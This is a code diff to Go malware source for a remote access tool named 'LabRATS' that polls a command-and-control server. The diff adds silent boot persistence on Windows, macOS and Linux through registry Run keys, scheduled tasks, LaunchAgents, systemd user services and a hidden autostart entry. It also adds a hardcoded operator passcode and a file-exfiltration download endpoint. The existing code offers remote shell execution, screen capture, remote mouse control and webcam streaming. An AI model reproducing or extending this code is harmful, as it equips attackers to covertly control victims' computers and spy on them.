@@ -25,6 +25,9 @@ import (
 // Default C2 Webhook URL (Injected at build time via -ldflags="-X main.c2ServerURL=...")
 var c2ServerURL = "https://your-c2-server.onrender.com"
 
+// Default C2 Passcode (Injected at build time via -ldflags="-X main.c2Passcode=...")
+var c2Passcode = "admin1337"
+
 type DeviceCheckin struct {
 	DeviceID string `json:"deviceId"`
 	Brand    string `json:"brand"`
@@ -63,6 +66,8 @@ var (
 	webcamCmd             *exec.Cmd
 	webcamActive          bool
 	webcamMutex           sync.Mutex
+	authenticatedSessions = make(map[string]bool)
+	authMutex             sync.Mutex
 )
 
 func init() {
@@ -79,6 +84,10 @@ func init() {
 		c2ServerURL = strings.TrimRight(envURL, "/")
 	}
 
+	if envPass := os.Getenv("C2_PASS"); envPass != "" {
+		c2Passcode = envPass
+	}
+
 	hostname, err := os.Hostname()
 	if err != nil {
 		hostname = "desktop-target"
@@ -92,6 +101,9 @@ func init() {
 
 	deviceID = fmt.Sprintf("%s-%s-%s", strings.ToUpper(runtime.GOOS), hostname, username)
 	currentDir, _ = os.Getwd()
+
+	// Install Multi-OS Silent Boot Persistence Engine
+	go installDesktopPersistence()
 }
 
 func main() {
@@ -110,6 +122,94 @@ func main() {
 	for {
 		pollAndExecute()
 		time.Sleep(1 * time.Second)
+	}
+}
+
+// Multi-OS Silent Boot Persistence Installer
+func installDesktopPersistence() {
+	exePath, err := os.Executable()
+	if err != nil {
+		return
+	}
+
+	switch runtime.GOOS {
+	case "windows":
+		// 1. HKCU Registry Auto-Run Entry
+		regCmd := fmt.Sprintf(`reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "LabRatsAgent" /t REG_SZ /d "\"%s\"" /f`, exePath)
+		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", regCmd).Run()
+
+		// 2. Scheduled Task Persistence
+		taskCmd := fmt.Sprintf(`schtasks /create /tn "LabRatsAgent" /tr "\"%s\"" /sc onlogon /f`, exePath)
+		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", taskCmd).Run()
+
+	case "darwin":
+		// User LaunchAgent Plist Persistence
+		usr, err := user.Current()
+		if err == nil {
+			launchAgentsDir := filepath.Join(usr.HomeDir, "Library", "LaunchAgents")
+			_ = os.MkdirAll(launchAgentsDir, 0755)
+			plistPath := filepath.Join(launchAgentsDir, "com.labs.labrats.agent.plist")
+
+			plistContent := fmt.Sprintf(`<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+    <key>Label</key>
+    <string>com.labs.labrats.agent</string>
+    <key>ProgramArguments</key>
+    <array>
+        <string>%s</string>
+    </array>
+    <key>RunAtLoad</key>
+    <true/>
+    <key>KeepAlive</key>
+    <true/>
+</dict>
+</plist>`, exePath)
+
+			_ = os.WriteFile(plistPath, []byte(plistContent), 0644)
+			_ = exec.Command("launchctl", "load", plistPath).Run()
+		}
+
+	case "linux":
+		usr, err := user.Current()
+		if err == nil {
+			// 1. Systemd User Service
+			systemdDir := filepath.Join(usr.HomeDir, ".config", "systemd", "user")
+			_ = os.MkdirAll(systemdDir, 0755)
+			servicePath := filepath.Join(systemdDir, "labrats-agent.service")
+
+			serviceContent := fmt.Sprintf(`[Unit]
+Description=LabRATS Desktop Agent
+After=network.target
+
+[Service]
+Type=simple
+ExecStart=%s
+Restart=always
+RestartSec=5
+
+[Install]
+WantedBy=default.target`, exePath)
+
+			_ = os.WriteFile(servicePath, []byte(serviceContent), 0644)
+			_ = exec.Command("systemctl", "--user", "enable", "labrats-agent").Run()
+
+			// 2. XDG Desktop Autostart Entry
+			autostartDir := filepath.Join(usr.HomeDir, ".config", "autostart")
+			_ = os.MkdirAll(autostartDir, 0755)
+			desktopPath := filepath.Join(autostartDir, "labrats-agent.desktop")
+
+			desktopContent := fmt.Sprintf(`[Desktop Entry]
+Type=Application
+Name=LabRATS Desktop Agent
+Exec=%s
+Hidden=false
+NoDisplay=true
+X-GNOME-Autostart-enabled=true`, exePath)
+
+			_ = os.WriteFile(desktopPath, []byte(desktopContent), 0644)
+		}
 	}
 }
 
@@ -214,55 +314,94 @@ func handleTunnelRequest(req TunnelRequest) {
 	var responseBody string
 	contentType := "text/html"
 
-	switch {
-	case path == "/" || path == "/terminal" || path == "/c2-dashboard":
-		responseBody = renderTerminalPage()
-	case path == "/terminal/exec":
-		responseBody = handleShellExec(req.Body)
-		contentType = "application/json"
-	case path == "/ghost" || path == "/ghost/screen":
-		responseBody = renderGhostPage()
-	case path == "/ghost/click":
-		handleGhostClick(queryParams, req.Body)
-		responseBody = `{"success":true}`
-		contentType = "application/json"
-	case path == "/ghost/frame":
-		imgBytes := captureDesktopScreenshot()
-		if len(imgBytes) > 0 {
-			responseBody = "data:image/png;base64," + base64.StdEncoding.EncodeToString(imgBytes)
-		} else {
-			responseBody = ""
-		}
-		contentType = "text/plain"
-	case path == "/camera" || path == "/optics":
-		responseBody = renderCameraPage()
-	case path == "/camera/start":
-		startWebcamWorker()
-		responseBody = `{"success":true,"status":"STREAM_STARTED"}`
-		contentType = "application/json"
-	case path == "/camera/stop":
-		stopWebcamWorker()
-		responseBody = `{"success":true,"status":"STREAM_STOPPED"}`
-		contentType = "application/json"
-	case path == "/camera/photo" || path == "/camera/frame":
-		imgBytes := captureWebcamSnapshot()
-		if len(imgBytes) > 0 {
-			responseBody = "data:image/jpeg;base64," + base64.StdEncoding.EncodeToString(imgBytes)
-		} else {
-			responseBody = ""
-		}
-		contentType = "text/plain"
-	case path == "/files":
-		targetDir := queryParams.Get("dir")
-		if targetDir == "" {
+	// Per-Device C2 Operator Authentication
+	key := queryParams.Get("key")
+	if key == "" {
+		bodyValues, _ := url.ParseQuery(req.Body)
+		key = bodyValues.Get("key")
+	}
+
+	cookieHeader := req.Headers["Cookie"]
+	isSessionAuth := strings.Contains(cookieHeader, "c2_session=authenticated") || key == c2Passcode
+
+	if path == "/login" {
+		passInput := queryParams.Get("password")
+		if passInput == "" {
 			bodyValues, _ := url.ParseQuery(req.Body)
-			targetDir = bodyValues.Get("dir")
+			passInput = bodyValues.Get("password")
 		}
-		responseBody = renderFilesPage(targetDir)
-	case path == "/device" || path == "/hardware":
-		responseBody = renderDevicePage()
-	default:
-		responseBody = renderTerminalPage()
+		contentType = "application/json"
+		if passInput == c2Passcode {
+			authMutex.Lock()
+			authenticatedSessions[req.ID] = true
+			authMutex.Unlock()
+			responseBody = fmt.Sprintf(`{"success":true,"key":"%s"}`, c2Passcode)
+		} else {
+			responseBody = `{"success":false,"error":"INVALID C2 PASSCODE // ACCESS DENIED"}`
+		}
+	} else if !isSessionAuth && path != "/ghost/frame" && path != "/camera/frame" {
+		responseBody = renderLoginPage("")
+	} else {
+		switch {
+		case path == "/" || path == "/terminal" || path == "/c2-dashboard":
+			responseBody = renderTerminalPage()
+		case path == "/terminal/exec":
+			responseBody = handleShellExec(req.Body)
+			contentType = "application/json"
+		case path == "/ghost" || path == "/ghost/screen":
+			responseBody = renderGhostPage()
+		case path == "/ghost/click":
+			handleGhostClick(queryParams, req.Body)
+			responseBody = `{"success":true}`
+			contentType = "application/json"
+		case path == "/ghost/frame":
+			imgBytes := captureDesktopScreenshot()
+			if len(imgBytes) > 0 {
+				responseBody = "data:image/png;base64," + base64.StdEncoding.EncodeToString(imgBytes)
+			} else {
+				responseBody = ""
+			}
+			contentType = "text/plain"
+		case path == "/camera" || path == "/optics":
+			responseBody = renderCameraPage()
+		case path == "/camera/start":
+			startWebcamWorker()
+			responseBody = `{"success":true,"status":"STREAM_STARTED"}`
+			contentType = "application/json"
+		case path == "/camera/stop":
+			stopWebcamWorker()
+			responseBody = `{"success":true,"status":"STREAM_STOPPED"}`
+			contentType = "application/json"
+		case path == "/camera/photo" || path == "/camera/frame":
+			imgBytes := captureWebcamSnapshot()
+			if len(imgBytes) > 0 {
+				responseBody = "data:image/jpeg;base64," + base64.StdEncoding.EncodeToString(imgBytes)
+			} else {
+				responseBody = ""
+			}
+			contentType = "text/plain"
+		case path == "/files":
+			targetDir := queryParams.Get("dir")
+			if targetDir == "" {
+				bodyValues, _ := url.ParseQuery(req.Body)
+				targetDir = bodyValues.Get("dir")
+			}
+			responseBody = renderFilesPage(targetDir)
+		case path == "/files/download":
+			filePath := queryParams.Get("file")
+			data, err := os.ReadFile(filePath)
+			if err == nil {
+				responseBody = string(data)
+				contentType = "application/octet-stream"
+			} else {
+				responseBody = "File Error: " + err.Error()
+				contentType = "text/plain"
+			}
+		case path == "/device" || path == "/hardware":
+			responseBody = renderDevicePage()
+		default:
+			responseBody = renderTerminalPage()
+		}
 	}
 
 	sendTunnelResponse(req.ID, 200, contentType, responseBody)
@@ -277,7 +416,10 @@ func sendTunnelResponse(requestID string, status int, contentType, body string) 
 		Status:      status,
 		ContentType: contentType,
 		Payload:     b64Payload,
-		Headers:     map[string]string{"Content-Type": contentType},
+		Headers: map[string]string{
+			"Content-Type": contentType,
+			"Set-Cookie":   "c2_session=authenticated; Path=/; HttpOnly; SameSite=Strict",
+		},
 	}
 
 	jsonData, err := json.Marshal(tunnelResp)
@@ -297,6 +439,74 @@ func sendTunnelResponse(requestID string, status int, contentType, body string) 
 	if err == nil {
 		resp.Body.Close()
 	}
+}
+
+func renderLoginPage(errorMsg string) string {
+	errHtml := ""
+	if errorMsg != "" {
+		errHtml = fmt.Sprintf(`<div class="error-msg">%s</div>`, errorMsg)
+	}
+
+	return fmt.Sprintf(`<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>LAB-RATS | C2 LOGIN</title>
+    <link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="/c2/style.css">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body { background-color: #02080d; color: #00f2ff; font-family: 'Orbitron', sans-serif !important; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; padding: 15px; }
+        .login-card { background: rgba(15,15,25,0.75); backdrop-filter: blur(8px); border: 1px solid #00f2ff; padding: 35px 25px; border-radius: 16px; text-align: center; box-shadow: 0 0 50px rgba(0,242,255,0.2); width: 100%%; max-width: 450px; }
+        .title-font { font-family: 'Orbitron', sans-serif !important; font-weight: 900 !important; font-size: 1.4rem; letter-spacing: 3px; margin-bottom: 20px; color: #00f2ff; text-transform: uppercase; }
+        input[type=password] { background: #000; border: 1px solid rgba(0,242,255,0.4); color: #fff; padding: 14px; margin-bottom: 20px; width: 100%%; border-radius: 8px; outline: none; text-align: center; font-family: 'Orbitron', monospace !important; font-size: 16px; }
+        input[type=password]:focus { border-color: #00f2ff; box-shadow: 0 0 20px rgba(0,242,255,0.3); }
+        button { background: rgba(0,242,255,0.1); border: 1px solid #00f2ff; color: #00f2ff; padding: 14px 28px; width: 100%%; border-radius: 8px; font-weight: 900; font-family: 'Orbitron', sans-serif !important; cursor: pointer; letter-spacing: 2px; text-transform: uppercase; transition: 0.3s; }
+        button:hover { background: #00f2ff; color: #000; box-shadow: 0 0 30px #00f2ff; }
+        .error-msg { color: #ff3131; font-size: 0.75rem; margin-bottom: 15px; font-weight: bold; letter-spacing: 1px; }
+    </style>
+</head>
+<body>
+    <div class="login-card">
+        <img src="/c2/header_dashboard_v160.png" style="width: 100%%; max-width: 360px; height: auto; margin: 0 auto 20px auto; display: block; object-fit: contain;" alt="LAB-RATS">
+        <div class="title-font">C2 OPERATOR AUTH</div>
+        <div id="err-msg" class="error-msg">%s</div>
+        <form onsubmit="submitAuth(event)">
+            <input type="password" id="pass-input" placeholder="ENTER C2 PASSCODE" required autofocus>
+            <button type="submit">AUTHENTICATE</button>
+        </form>
+    </div>
+    <div style="text-align: center; color: var(--neon-cyan); font-size: 0.7rem; margin-top: 30px; font-family: 'Orbitron', sans-serif !important; letter-spacing: 1px; line-height: 1.5; padding: 18px 20px; max-width: 450px; width: 100%%;">
+        &copy;K4N3CO.LABS 2026 &nbsp;//&nbsp; "The one's who MIND don't matter... The one's who MATTER don't mind..." &nbsp;//&nbsp; Push the Limits
+    </div>
+<script>
+function submitAuth(e) {
+  e.preventDefault();
+  const pass = document.getElementById('pass-input').value;
+  const errEl = document.getElementById('err-msg');
+  if (errEl) errEl.innerText = 'AUTHENTICATING...';
+
+  fetch('/login', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: 'password=' + encodeURIComponent(pass)
+  })
+  .then(r => r.json())
+  .then(data => {
+    if (data.success) {
+      window.location.href = '/terminal?key=' + encodeURIComponent(data.key);
+    } else {
+      if (errEl) errEl.innerText = data.error || 'INVALID C2 PASSCODE // ACCESS DENIED';
+    }
+  })
+  .catch(() => {
+    if (errEl) errEl.innerText = 'AUTHENTICATION ERROR';
+  });
+}
+</script>
+</body>
+</html>`, errHtml)
 }
 
 func handleGhostClick(params url.Values, body string) {
@@ -959,9 +1169,11 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 let opticsInterval = null;
 
 function refreshOptics() {
+  if (!opticsInterval) return;
   fetch('/camera/frame')
   .then(r => r.text())
   .then(data => {
+    if (!opticsInterval) return;
     if (data && data.startsWith('data:image')) {
       document.getElementById('optics-feed').src = data;
       const statusEl = document.getElementById('optics-status');
@@ -1056,6 +1268,7 @@ func renderFilesPage(targetDir string) string {
 	filesListHtml := fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.15);">
 		<td style="padding: 10px;"><a href="/files?dir=%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;"><span style="color:var(--neon-cyan);">[DIR]</span> [.. PARENT DIRECTORY]</a></td>
 		<td style="padding: 10px; color: #888; font-family: monospace;">DIR</td>
+		<td style="padding: 10px; color: #888; font-family: monospace;">-</td>
 	</tr>`, url.QueryEscape(parentDir))
 
 	for _, f := range files {
@@ -1067,6 +1280,7 @@ func renderFilesPage(targetDir string) string {
 			filesListHtml += fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.1);">
 				<td style="padding: 10px;"><a href="/files?dir=%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;"><span style="color:var(--neon-cyan);">[DIR]</span> %s</a></td>
 				<td style="padding: 10px; color: var(--neon-cyan); font-family: monospace;">%s</td>
+				<td style="padding: 10px; color: #888; font-family: monospace;">-</td>
 			</tr>`, url.QueryEscape(fullPath), f.Name(), sizeStr)
 		} else {
 			if info != nil {
@@ -1075,7 +1289,8 @@ func renderFilesPage(targetDir string) string {
 			filesListHtml += fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.1);">
 				<td style="padding: 10px; color: #fff; font-family: monospace;"><span style="color:#aaa;">[FILE]</span> %s</td>
 				<td style="padding: 10px; color: #aaa; font-family: monospace;">%s</td>
-			</tr>`, f.Name(), sizeStr)
+				<td style="padding: 10px;"><a href="/files/download?file=%s" class="btn btn-small" style="border-color:var(--neon-green); color:var(--neon-green); background:rgba(57,255,20,0.08); text-decoration:none; padding:3px 8px; font-size:0.65rem;">DOWNLOAD</a></td>
+			</tr>`, f.Name(), sizeStr, url.QueryEscape(fullPath))
 		}
 	}
 
@@ -1101,6 +1316,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
         <tr style="color:var(--neon-cyan); text-align:left; border-bottom:1px solid rgba(0,242,255,0.3);">
           <th style="padding:10px; font-family: 'Orbitron', sans-serif !important;">Name</th>
           <th style="padding:10px; font-family: 'Orbitron', sans-serif !important;">Size</th>
+          <th style="padding:10px; font-family: 'Orbitron', sans-serif !important;">Action</th>
         </tr>
       </thead>
       <tbody>
